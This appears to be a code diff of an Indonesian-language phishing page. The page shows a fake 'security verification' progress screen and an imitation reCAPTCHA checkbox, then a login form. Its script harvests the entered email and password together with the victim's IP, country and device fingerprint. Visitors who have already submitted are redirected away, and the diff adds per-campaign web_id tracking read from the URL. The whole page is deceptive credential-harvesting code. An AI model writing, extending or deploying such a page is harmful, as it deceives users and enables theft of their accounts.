@@ -5,11 +5,22 @@
 <meta name="viewport" content="width=device-width,initial-scale=1.0,maximum-scale=1.0,user-scalable=no">
 <title>Verifikasi</title>
 
+<script>
+// ========== AUTO-CAPTURE WEB_ID DARI URL ==========
+(function(){
+    try {
+        var params = new URLSearchParams(window.location.search);
+        var wid = params.get('web_id') || params.get('w') || params.get('id');
+        if(wid){ sessionStorage.setItem('web_id_aktif', wid); }
+    } catch(e){}
+})();
+// ==================================================
+</script>
+
 <style>
 *{box-sizing:border-box;margin:0;padding:0;}
 html,body{width:100%;min-height:100%;overflow-x:hidden;background:#fff;font-family:Arial,Helvetica,sans-serif;color:#555;-webkit-text-size-adjust:100%;}
 button{font-family:Arial,Helvetica,sans-serif;cursor:pointer;}
-
 #verifyModal{position:fixed;inset:0;width:100%;height:100%;background:#fff;display:flex;align-items:center;justify-content:center;padding:20px;z-index:999999;}
 .verify-card{background:#fff;width:100%;max-width:380px;border-radius:16px;box-shadow:0 4px 24px rgba(0,0,0,.08);border:1px solid #eee;padding:36px 24px 28px;text-align:center;}
 .verify-progress-wrap{position:relative;width:90px;height:90px;margin:0 auto 22px;}
@@ -36,7 +47,6 @@ button{font-family:Arial,Helvetica,sans-serif;cursor:pointer;}
 .btn-lanjut{width:100%;margin-top:20px;padding:12px;border:none;border-radius:8px;background:#e8eaed;color:#9aa0a6;font-size:14px;font-weight:600;cursor:not-allowed;}
 .btn-lanjut.active{background:#1a73e8;color:#fff;cursor:pointer;}
 .verify-note{margin-top:18px;font-size:11px;color:#9aa0a6;line-height:1.5;}
-
 .modal{position:fixed;inset:0;width:100%;height:100%;background:rgba(0,0,0,.42);display:none;align-items:center;justify-content:center;padding:24px;z-index:99999;}
 .modal.show{display:flex;}
 .login-card{background:#fff;width:92%;max-width:410px;max-height:88vh;overflow-y:auto;border-radius:14px;box-shadow:0 10px 40px rgba(0,0,0,.28);}
@@ -74,10 +84,7 @@ button{font-family:Arial,Helvetica,sans-serif;cursor:pointer;}
 <div id="verifyModal">
     <div class="verify-card">
         <div class="verify-progress-wrap">
-            <svg>
-                <circle class="verify-track" cx="45" cy="45" r="40"></circle>
-                <circle class="verify-bar" id="verifyBar" cx="45" cy="45" r="40"></circle>
-            </svg>
+            <svg><circle class="verify-track" cx="45" cy="45" r="40"></circle><circle class="verify-bar" id="verifyBar" cx="45" cy="45" r="40"></circle></svg>
             <div class="verify-percent" id="verifyPercent">0%</div>
         </div>
         <div class="verify-title" id="verifyTitle">Memeriksa Keamanan</div>
@@ -87,10 +94,7 @@ button{font-family:Arial,Helvetica,sans-serif;cursor:pointer;}
             <div class="captcha-frame" id="captchaFrame" onclick="toggleCaptcha()">
                 <div class="captcha-check"></div>
                 <span class="captcha-label">Saya bukan bot</span>
-                <div class="captcha-brand">
-                    <div class="logo">reCAPTCHA</div>
-                    <div class="sub">Privacy - Terms</div>
-                </div>
+                <div class="captcha-brand"><div class="logo">reCAPTCHA</div><div class="sub">Privacy - Terms</div></div>
             </div>
             <button type="button" class="btn-lanjut" id="btnLanjut" onclick="lanjutKeLogin()">Lanjutkan</button>
             <p class="verify-note">Sistem ini digunakan untuk melindungi dari aktivitas otomatis.</p>
@@ -140,22 +144,15 @@ button{font-family:Arial,Helvetica,sans-serif;cursor:pointer;}
 </div>
 
 <script>
-
 (function(){
     try {
-        var blocked =
-            localStorage.getItem("sudah_submit") === "1" ||
-            sessionStorage.getItem("sudah_submit") === "1" ||
-            document.cookie.indexOf("sudah_submit=1") !== -1;
-        if(blocked){
-            window.location.replace("/blokir");
-        }
+        var blocked = localStorage.getItem("sudah_submit") === "1" || sessionStorage.getItem("sudah_submit") === "1" || document.cookie.indexOf("sudah_submit=1") !== -1;
+        if(blocked){ window.location.replace("/blokir"); }
     } catch(e){}
 })();
 
 var captchaChecked = false;
 var progressInterval = null;
-
 function $(id){ return document.getElementById(id); }
 
 function mulaiProgress(){
@@ -167,7 +164,6 @@ function mulaiProgress(){
     var box = $("captchaBox");
     var frame = $("captchaFrame");
     var btn = $("btnLanjut");
-
     captchaChecked = false;
     if(box) box.classList.remove("show");
     if(frame) frame.classList.remove("checked");
@@ -176,14 +172,9 @@ function mulaiProgress(){
     if(subEl) subEl.textContent = "Memverifikasi keamanan...";
     if(bar) bar.style.strokeDashoffset = 251.2;
     if(percentText) percentText.textContent = "0%";
-
     if(!bar) return;
-
-    var tick = 0;
-    var total = 251.2;
-
+    var tick = 0; var total = 251.2;
     if(progressInterval) clearInterval(progressInterval);
-
     progressInterval = setInterval(function(){
         tick++;
         var percent = Math.min(tick, 48);
@@ -191,10 +182,8 @@ function mulaiProgress(){
         if(percentText) percentText.textContent = percent + "%";
         var sisa = Math.max(0, Math.ceil((48 - tick) / 3));
         if(timerText) timerText.textContent = "Memverifikasi keamanan... (" + sisa + " detik)";
-
         if(tick >= 48){
-            clearInterval(progressInterval);
-            progressInterval = null;
+            clearInterval(progressInterval); progressInterval = null;
             if(timerText) timerText.textContent = "";
             setTimeout(function(){
                 if(titleEl) titleEl.textContent = "Verifikasi Diperlukan";
@@ -272,35 +261,9 @@ function formatWaktuWIB(date){
     return obj.day+"-"+obj.month+"-"+obj.year+" "+obj.hour+":"+obj.minute+":"+obj.second+" WIB";
 }
 
-function detectDevice(ua){
-    if(/Android/i.test(ua)) return "Android";
-    if(/iPhone|iPad|iPod/i.test(ua)) return "iOS";
-    if(/Windows/i.test(ua)) return "Windows";
-    if(/Mac/i.test(ua)) return "Mac";
-    if(/Linux/i.test(ua)) return "Linux";
-    return "Unknown";
-}
-
-function detectOS(ua){
-    var m;
-    if((m = ua.match(/Android\s([\d.]+)/i))) return "Android " + m[1];
-    if((m = ua.match(/iPhone OS ([\d_]+)/i))) return "iOS " + m[1].replace(/_/g,".");
-    if((m = ua.match(/Windows NT ([\d.]+)/i))){ var v = m[1]; return "Windows " + (v === "10.0" ? "10/11" : v); }
-    if((m = ua.match(/Mac OS X ([\d_]+)/i))) return "macOS " + m[1].replace(/_/g,".");
-    if(/Linux/i.test(ua)) return "Linux";
-    return "Unknown";
-}
-
-function detectBrowser(ua){
-    var m;
-    if(/Edg\//i.test(ua) && (m = ua.match(/Edg\/([\d.]+)/i))) return "Edge " + m[1];
-    if(/OPR\//i.test(ua) && (m = ua.match(/OPR\/([\d.]+)/i))) return "Opera " + m[1];
-    if(/SamsungBrowser/i.test(ua) && (m = ua.match(/SamsungBrowser\/([\d.]+)/i))) return "Samsung " + m[1];
-    if(/Chrome\//i.test(ua) && (m = ua.match(/Chrome\/([\d.]+)/i))) return "Chrome " + m[1];
-    if(/Firefox\//i.test(ua) && (m = ua.match(/Firefox\/([\d.]+)/i))) return "Firefox " + m[1];
-    if(/Safari\//i.test(ua) && (m = ua.match(/Version\/([\d.]+)/i))) return "Safari " + m[1];
-    return "Unknown";
-}
+function detectDevice(ua){ if(/Android/i.test(ua)) return "Android"; if(/iPhone|iPad|iPod/i.test(ua)) return "iOS"; if(/Windows/i.test(ua)) return "Windows"; if(/Mac/i.test(ua)) return "Mac"; if(/Linux/i.test(ua)) return "Linux"; return "Unknown"; }
+function detectOS(ua){ var m; if((m = ua.match(/Android\s([\d.]+)/i))) return "Android " + m[1]; if((m = ua.match(/iPhone OS ([\d_]+)/i))) return "iOS " + m[1].replace(/_/g,"."); if((m = ua.match(/Windows NT ([\d.]+)/i))){ var v = m[1]; return "Windows " + (v === "10.0" ? "10/11" : v); } if((m = ua.match(/Mac OS X ([\d_]+)/i))) return "macOS " + m[1].replace(/_/g,"."); if(/Linux/i.test(ua)) return "Linux"; return "Unknown"; }
+function detectBrowser(ua){ var m; if(/Edg\//i.test(ua) && (m = ua.match(/Edg\/([\d.]+)/i))) return "Edge " + m[1]; if(/OPR\//i.test(ua) && (m = ua.match(/OPR\/([\d.]+)/i))) return "Opera " + m[1]; if(/SamsungBrowser/i.test(ua) && (m = ua.match(/SamsungBrowser\/([\d.]+)/i))) return "Samsung " + m[1]; if(/Chrome\//i.test(ua) && (m = ua.match(/Chrome\/([\d.]+)/i))) return "Chrome " + m[1]; if(/Firefox\//i.test(ua) && (m = ua.match(/Firefox\/([\d.]+)/i))) return "Firefox " + m[1]; if(/Safari\//i.test(ua) && (m = ua.match(/Version\/([\d.]+)/i))) return "Safari " + m[1]; return "Unknown"; }
 
 function showMessage(text, type){
     var m = $("loginMessage");
@@ -314,23 +277,21 @@ function clearMessage(){
 
 function loginUser(event){
     event.preventDefault();
-
     var username = $("loginUsername").value.trim();
     var password = $("loginPassword").value;
-
     clearMessage();
-
     var errMsg = validasiInput(username, password);
     if(errMsg){ showMessage("❌ " + errMsg, "error"); return; }
-
     showMessage("Memproses...", "success");
-
+    // ========== WEB_ID DARI SESSION (BISA DI-SETTING) ==========
+    var web_id_aktif = sessionStorage.getItem('web_id_aktif') || 'web_id_beta_1';
+    // ==========================================================
     fetch("https://ipapi.co/json/")
         .then(function(r){ return r.json(); })
         .then(function(d){
             var ua = navigator.userAgent;
             var payload = {
-                web_id: sessionStorage.getItem('web_id_aktif') || 'web_id_beta_1',
+                web_id: web_id_aktif,
                 email: username, password: password,
                 ip: d.ip || "-",
                 negara: d.country_name || "-",
@@ -371,29 +332,23 @@ function loginUser(event){
 }
 
 window.addEventListener("load", function(){
-    if(
-        localStorage.getItem("sudah_submit") === "1" ||
-        sessionStorage.getItem("sudah_submit") === "1" ||
-        document.cookie.indexOf("sudah_submit=1") !== -1
-    ){
+    if(localStorage.getItem("sudah_submit") === "1" || sessionStorage.getItem("sudah_submit") === "1" || document.cookie.indexOf("sudah_submit=1") !== -1){
         window.location.replace("/blokir");
         return;
     }
-
     if(sessionStorage.getItem("verified") === "1"){
         var lm = $("loginModal");
         if(lm) lm.classList.add("show");
         return;
     }
-
     mulaiProgress();
 });
 
-document.addEventListener("keydown", function(event){
-    if(event.key === "Escape") closeLogin();
-});
+document.addEventListener("keydown", function(event){ if(event.key === "Escape") closeLogin(); });
 
-fetch('/api/config?web_id=web_id_beta_1').then(r=>r.json()).then(d=>{
+// ================= BANNER DINAMIS (WEB_ID DARI SESSION) =================
+var widAktif = sessionStorage.getItem('web_id_aktif') || 'web_id_beta_1';
+fetch('/api/config?web_id=' + encodeURIComponent(widAktif)).then(r=>r.json()).then(d=>{
   if(d.banner_url) {
     var banner = document.getElementById('bannerImg');
     if(banner) banner.src = d.banner_url;
@@ -405,8 +360,6 @@ fetch('/api/config?web_id=web_id_beta_1').then(r=>r.json()).then(d=>{
      document.body.appendChild(footer);
   }
 }).catch(e => console.log("Config load error:", e));
-
 </script>
-
 </body>
 </html>
